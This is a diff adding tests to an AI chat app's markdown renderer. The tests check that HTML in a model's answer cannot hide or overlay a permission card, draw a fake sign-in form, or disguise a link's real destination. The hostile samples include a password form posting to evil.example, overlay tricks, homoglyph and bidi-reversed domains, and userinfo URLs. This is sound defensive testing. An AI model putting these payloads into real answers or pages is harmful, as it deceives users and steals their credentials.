@@ -6,6 +6,7 @@ import { App } from '../../ui/App.tsx';
 import { Composer } from '../../ui/Composer.tsx';
 import { closeMenu, menu } from '../../ui/contextmenu.ts';
 import { amount, compact, lang, money, percent, t, useLanguage } from '../../ui/i18n.ts';
+import { Markdown, renderMarkdown } from '../../ui/markdown.tsx';
 import { Running } from '../../ui/Running.tsx';
 import { Sidebar } from '../../ui/Sidebar.tsx';
 import { keepRows } from '../../ui/sidebar.ts';
@@ -165,6 +166,201 @@ check('calm: the answer is still sanitised block by block, raw HTML included, an
     }
   }
   equal((window as unknown as { __calmXss?: number }).__calmXss, undefined);
+});
+
+check('calm: HTML in an answer cannot restyle the window, cover it or draw a sign-in box, and its own pieces still draw', () => {
+  const hostile = [
+    'Hello\n<style>.calm-card{display:none}</style>',
+    'Hello <svg width="9" height="9"><style>.calm-card{display:none}</style></svg>',
+    '<div class="btn primary" style="position:fixed;inset:0;z-index:99">Allow</div>',
+    '<form action="https://evil.example"><input type="password" placeholder="Password"><input type="checkbox"><button class="btn primary">Sign in</button>'
+      + '<textarea>x</textarea><select><option>x</option></select></form>',
+    '<dialog open><table width="600" height="300"><tr><td>Sign in again</td></tr></table></dialog>',
+    '<div><svg width="9" height="9" overflow="visible"><rect x="-900" y="-900" width="4000" height="4000"/></svg></div>',
+    '<div><svg width="600" height="60" transform="translate(0 90)"><rect width="600" height="60"/></svg></div>',
+    // Neither shows in a rectangle or to the pointer, so the markup itself has to be gone.
+    '<div><svg width="560" height="150"><rect width="560" height="150"/><animateTransform attributeName="transform" type="translate" values="0 190;0 190" begin="0s" dur="100s" repeatCount="indefinite"/></svg></div>',
+    '<div><svg width="600" height="60" filter="drop-shadow(0 90px 0 #2c8f4a)"><rect width="600" height="60"/></svg></div>',
+    '<div><math><mpadded height="0" depth="0"><mtext><table width="600" height="300"><tr><td>Safe to run</td></tr></table></mtext></mpadded></math></div>',
+    '<span id="calm-id" name="calm-name" data-motion="none" data-state="waiting" role="alert" aria-label="Sign in"><label for="calm-setting">x</label></span>',
+  ];
+  for (const text of hostile) {
+    // The card stands right under the answer, as a permission card does.
+    const root = surface();
+    const md = document.createElement('div');
+    md.className = 'md';
+    const card = document.createElement('div');
+    card.className = 'calm-card';
+    card.style.cssText = 'position:relative;height:60px';
+    card.textContent = 'This command deletes files';
+    root.append(md, card);
+    try {
+      renderMarkdown(md, `Before.\n\n${text}\n\nAfter.`);
+      equal(getComputedStyle(card).display, 'block', text);
+      const box = card.getBoundingClientRect();
+      for (const el of md.querySelectorAll('*')) ok(el.closest('svg svg, svg > *') || el.getBoundingClientRect().bottom <= box.top + 1, `${el.localName} lies over the card: ${text}`);
+      ok(md.contains(document.elementFromPoint(20, 10)) && card.contains(document.elementFromPoint(300, box.top + 30)), `the card is reached: ${text}`);
+      equal(md.querySelector('style, form, dialog, textarea, select, option, button, input, mpadded, svg[transform], svg[filter], svg > animateTransform, [overflow], [style], [id], [name], [for], [role], [data-motion], [data-state], [aria-label], [class]')?.outerHTML, undefined, text);
+    } finally {
+      root.remove();
+    }
+  }
+  // Whatever way out nobody thought of: a drawing that did leave its place is cut at the edge of the answer's own text.
+  const edge = surface();
+  const dispose = render(() => createComponent(Markdown, { text: 'Before.\n\n<div><svg width="600" height="60"><rect width="600" height="60"/></svg></div>' }), edge);
+  try {
+    const drawing = edge.querySelector<SVGElement>('svg')!;
+    const { bottom } = edge.getBoundingClientRect();
+    ok(drawing.contains(document.elementFromPoint(30, bottom - 30)), 'the drawing draws');
+    drawing.style.transform = 'translateY(90px)';
+    ok(!drawing.contains(document.elementFromPoint(30, bottom + 30)), 'and nothing of it lies outside the answer');
+  } finally {
+    dispose();
+    edge.remove();
+  }
+  const view = thread([question, answer({ text: '- [x] Tested\n- [ ] Shipped\n\n| a | b |\n| :-: | --: |\n| 1 | 2 |\n\n```ts\nlet a = 1;\n```\n\nSee `src/app.ts:42`, `Thread.tsx:7`, [notes](C:/work/notes.md), <b>raw</b> and <kbd>Ctrl</kbd>.' })]);
+  try {
+    const md = view.root.querySelector('.ai .md')!;
+    deepEqual([...md.querySelectorAll<HTMLInputElement>('li input[type="checkbox"]')].map((box) => [box.checked, box.disabled]), [[true, true], [false, true]]);
+    deepEqual([...md.querySelectorAll('td')].map((cell) => cell.align), ['center', 'right']);
+    equal(md.querySelector('.cb-lang')?.textContent, 'ts');
+    ok(md.querySelector('.codeblock button.cb-copy') && md.querySelector('pre > code.language-ts'), 'the code block keeps its bar, its copy button and its language');
+    deepEqual([...md.querySelectorAll<HTMLElement>('a.file-ref')].map((file) => file.dataset.file), ['src/app.ts:42', 'Thread.tsx:7', 'C:/work/notes.md']);
+    ok(md.querySelector('b') && md.querySelector('kbd'), 'harmless HTML still draws');
+  } finally {
+    view.close();
+  }
+});
+
+check('calm: a link in an answer says where it really goes, and its menu copies that address', async () => {
+  const evil = 'https://evil.example/login?next=1';
+  // What the answer wrote, and what the link reads as on screen.
+  const lying: [string, string][] = [
+    [`[github.com/login](${evil} "github.com")`, 'github.com/login (evil.example)'],
+    [`see <a href="${evil}" title="github.com" aria-label="github.com"><b title="github.com">git</b>hub.com</a>`, 'github.com (evil.example)'],
+    [`see <a data-file="" href="HTTPS://evil.example/login?next=1">www.github.com</a>`, 'www.github.com (evil.example)'],
+    [`[Sign in at https://github.com.](${evil})`, 'Sign in at https://github.com. (evil.example)'],
+    [`[http://localhost:3000](${evil})`, 'http://localhost:3000 (evil.example)'],
+    [`[git\u200bhub.com](${evil})`, 'git\u200bhub.com (evil.example)'],
+    [`[github\ufe0f.com](${evil})`, 'github\ufe0f.com (evil.example)'],
+    [`[github\u034f.com/login](${evil})`, 'github\u034f.com/login (evil.example)'],
+    [`[github\u200a.com](${evil})`, 'github\u200a.com (evil.example)'],
+    [`[github\u00b7com](${evil})`, 'github\u00b7com (evil.example)'],
+    [`[github.com\u2215login](${evil})`, 'github.com\u2215login (evil.example)'],
+    [`[github.com\u2014official](${evil})`, 'github.com\u2014official (evil.example)'],
+    [`[github.com's page](${evil})`, "github.com's page (evil.example)"],
+    [`see <a href="${evil}">github<br>.com <b>github.com</b><br>x</a>`, 'github .com github.com x (evil.example)'],
+  ];
+  for (const [text, shown] of lying) {
+    const view = thread([question, answer({ text: `Open ${text} now.` })]);
+    try {
+      const link = view.root.querySelector<HTMLAnchorElement>('.ai .md a')!;
+      equal(link.textContent, shown, text);
+      equal(link.title, evil, text);
+      equal(link.querySelector('[title]'), null, 'nothing inside the link says otherwise');
+    } finally {
+      view.close();
+    }
+  }
+  // What the words say and what is drawn are the same: nothing hidden, shrunk or turned around inside a link, or by what holds it.
+  const disguised: [string, string][] = [
+    [`<a href="${evil}">github<span hidden>x </span>.com</a>`, 'githubx .com'],
+    [`<a href="${evil}">github<ruby><rp>x </rp></ruby>.com</a>`, 'github x .com'],
+    [`<a href="${evil}">github<datalist>x </datalist>.com</a>`, 'github x .com'],
+    [`<a href="${evil}">github<small><small><small><small><small>x</small></small></small></small></small>.com</a>`, 'github x .com'],
+    [`<a href="${evil}">github<svg width="1" height="1"><text>x</text></svg>.com</a>`, 'github x .com'],
+    [`<a href="${evil}"><bdo dir="rtl">moc.buhtig</bdo></a>`, 'moc.buhtig'],
+    [`<bdo dir="rtl"><a href="${evil}">moc.buhtig</a></bdo>`, 'moc.buhtig'],
+    [`[\u202emoc.buhtig](${evil})`, 'moc.buhtig'],
+    [`\u202e[moc.buhtig](${evil})\u202c`, 'moc.buhtig'],
+    [`[\u200fcom\u200f.\u200fgithub](${evil})`, 'com.github'],
+  ];
+  // The letters in the order the eye meets them.
+  const seen = (link: Element) => {
+    const letters: [number, string][] = [];
+    const texts = document.createTreeWalker(link, NodeFilter.SHOW_TEXT);
+    for (let node = texts.nextNode() as Text | null; node; node = texts.nextNode() as Text | null) {
+      for (let at = 0; at < node.length; at++) {
+        const range = document.createRange();
+        range.setStart(node, at);
+        range.setEnd(node, at + 1);
+        const box = range.getBoundingClientRect();
+        if (box.width > 1 && node.data[at]!.trim()) letters.push([box.left, node.data[at]!]);
+      }
+    }
+    return letters.sort((a, b) => a[0] - b[0]).map(([, letter]) => letter).join('');
+  };
+  for (const [text, shown] of disguised) {
+    const view = thread([question, answer({ text: `Go: ${text}` })]);
+    try {
+      const link = view.root.querySelector<HTMLAnchorElement>('.ai .md a')!;
+      equal(link.textContent!.replace(/\s+/g, ' ').trim(), shown, text);
+      equal(seen(link), shown.replace(/ /g, ''), `drawn as it reads: ${text}`);
+      equal(link.title, evil, text);
+    } finally {
+      view.close();
+    }
+  }
+  const honest: [string, string, string][] = [
+    ['[docs](https://example.com/docs "github.com")', 'docs', 'https://example.com/docs'],
+    ['https://www.example.com/a?to=github.com', 'https://www.example.com/a?to=github.com', 'https://www.example.com/a?to=github.com'],
+    ['[example.com](https://www.example.com/)', 'example.com', 'https://www.example.com/'],
+    ['[README.md](https://example.com/README.md)', 'README.md', 'https://example.com/README.md'],
+    ['[Node.js 22.1](https://example.com/)', 'Node.js 22.1', 'https://example.com/'],
+    ['[console.log](https://example.com/)', 'console.log', 'https://example.com/'],
+    ['[main.rs#L10](https://example.com/)', 'main.rs#L10', 'https://example.com/'],
+    ['[Node.js/Express](https://example.com/)', 'Node.js/Express', 'https://example.com/'],
+    ['[index.html?x=1](https://example.com/)', 'index.html?x=1', 'https://example.com/'],
+    ['https://example.com/a,github.com/https://github.com', 'https://example.com/a,github.com/https://github.com', 'https://example.com/a,github.com/https://github.com'],
+    ['[**Read** `the` docs \u2764\ufe0f](https://example.com/)', 'Read the docs \u2764\ufe0f', 'https://example.com/'],
+    ['[\u05e9\u05dc\u05d5\u05dd example.com](https://example.com/)', '\u05e9\u05dc\u05d5\u05dd example.com', 'https://example.com/'],
+    ['[\u70b9\u51fb\u8fd9\u91cc\u3002\u66f4\u591a](https://example.com/)', '\u70b9\u51fb\u8fd9\u91cc\u3002\u66f4\u591a', 'https://example.com/'],
+    // A drawing inside a link has no words of its own: the site is what it says.
+    ['<a href="https://example.com/"><svg width="9" height="9"></svg></a>', '(example.com)', 'https://example.com/'],
+    ['[m\u00fcnchen.de](https://m\u00fcnchen.de/)', 'm\u00fcnchen.de', 'https://xn--mnchen-3ya.de/'],
+    // One Cyrillic letter: the words look like another site and only the real spelling tells them apart.
+    ['[g\u0456thub.com](https://g\u0456thub.com/)', 'g\u0456thub.com (xn--gthub-n2e.com)', 'https://xn--gthub-n2e.com/'],
+    ['[github.com](https://github.com@evil.example/)', 'github.com (evil.example)', 'https://evil.example/'],
+  ];
+  for (const [text, words, title] of honest) {
+    const view = thread([question, answer({ text: `Open ${text} now.` })]);
+    try {
+      const link = view.root.querySelector<HTMLAnchorElement>('.ai .md a')!;
+      deepEqual([link.textContent, link.title], [words, title], text);
+    } finally {
+      view.close();
+    }
+  }
+  // A link alone in its paragraph to a picture is drawn by another part, with the same words.
+  const alone = thread([question, answer({ text: `Look:\n\n[github.com/login](https://evil.example/a.png)` })]);
+  try {
+    ok(alone.root.querySelector('.ai .md')!.textContent!.includes('github.com/login (evil.example)'), alone.root.querySelector('.ai .md')!.innerHTML);
+  } finally {
+    alone.close();
+  }
+
+  const view = thread([question, answer({ text: `Open [docs](${evil}) and \`src/app.ts:4\`.` })]);
+  const clipboard = Object.getOwnPropertyDescriptor(navigator, 'clipboard');
+  const written: string[] = [];
+  Object.defineProperty(navigator, 'clipboard', { configurable: true, value: { writeText: async (text: string) => { written.push(text); } } });
+  const press = (selector: string) => view.root.querySelector(selector)!.dispatchEvent(new MouseEvent('contextmenu', { bubbles: true, cancelable: true, button: 2 }));
+  try {
+    press('.ai .md a:not(.file-ref)');
+    const item = menu()?.items.find((entry) => entry.id === 'copy-link');
+    equal(item?.label, t('menu.copyLink'));
+    item!.run!();
+    deepEqual(written, [evil]);
+    closeMenu();
+    for (const other of ['.ai .md a.file-ref', '.ai .md p']) {
+      press(other);
+      ok(!menu()!.items.some((entry) => entry.id === 'copy-link'), `${other} is no web link`);
+      closeMenu();
+    }
+  } finally {
+    closeMenu();
+    if (clipboard) Object.defineProperty(navigator, 'clipboard', clipboard); else delete (navigator as { clipboard?: unknown }).clipboard;
+    view.close();
+  }
 });
 
 check('calm: a reference link whose definition streams in later becomes a link, and stays one when the answer ends', () => {
